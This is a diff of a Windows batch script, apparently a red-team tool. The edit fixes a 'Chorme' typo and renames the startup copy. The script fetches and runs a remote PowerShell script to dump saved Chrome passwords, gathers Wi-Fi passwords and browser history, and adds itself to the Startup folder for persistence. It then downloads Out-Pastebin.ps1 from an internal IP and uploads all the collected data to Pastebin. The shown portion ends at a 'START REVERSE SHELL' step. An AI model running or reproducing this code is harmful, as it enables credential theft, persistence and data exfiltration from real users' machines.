@@ -8,7 +8,7 @@ powershell.exe "wget https://raw.githubusercontent.com/BankSecurity/Red_Team/mas
 echo HOST RECON COMPLETED at C:\Windows\Temp\Host_Recon_Complete.txt
 
 echo RETRIEVING CHROME PASSWORDS
-powershell.exe "iex (iwr https://raw.githubusercontent.com/kerrymilan/Get-ChromeCreds2/master/Get-ChromeCreds2.ps1);" >> C:\Windows\Temp\Chorme_PW.txt
+powershell.exe "iex (iwr https://raw.githubusercontent.com/kerrymilan/Get-ChromeCreds2/master/Get-ChromeCreds2.ps1);" >> C:\Windows\Temp\Chrome_PW.txt
 echo CHROME PASSWORDS RETRIEVED
 
 echo GET WIFI PASSWORDS
@@ -33,11 +33,11 @@ REM soundrecorder /FILE C:\Windows\Temp\audio.wma /DURATION 00:00:10
 REM echo SOUND RECORDED
 
 echo SET PERSISTENCE
-copy C:\Windows\Temp\RECON.bat "C:\Users\Bank_Security\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\RECON.bat" 
+copy C:\Windows\Temp\AUTO_RECON.bat "C:\Users\Bank_Security\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\AUTO_RECON.bat"
 echo PERSISTENCE DONE
 
 echo START EXFILTRATION
-powershell.exe IEX (iwr http://172.16.217.130/Out-Pastebin.ps1); Out-Pastebin -InputObject $(Get-Content C:\Windows\Temp\Check_EDR_Presence.txt, C:\Windows\Temp\Host_Recon_Complete.txt, C:\Windows\Temp\Chorme_PW.txt, C:\Windows\Temp\Wifi_PW.txt, C:\Windows\Temp\Browsers_History.txt) -PasteTitle "Full_Recon_$env:computername" -ExpiresIn 10M -Visibility Private
+powershell.exe IEX (iwr http://172.16.217.130/Out-Pastebin.ps1); Out-Pastebin -InputObject $(Get-Content C:\Windows\Temp\Check_EDR_Presence.txt, C:\Windows\Temp\Host_Recon_Complete.txt, C:\Windows\Temp\Chrome_PW.txt, C:\Windows\Temp\Wifi_PW.txt, C:\Windows\Temp\Browsers_History.txt) -PasteTitle "Full_Recon_$env:computername" -ExpiresIn 10M -Visibility Private
 echo EXFILTRATION COMPLETED
 
 echo START REVERSE SHELL
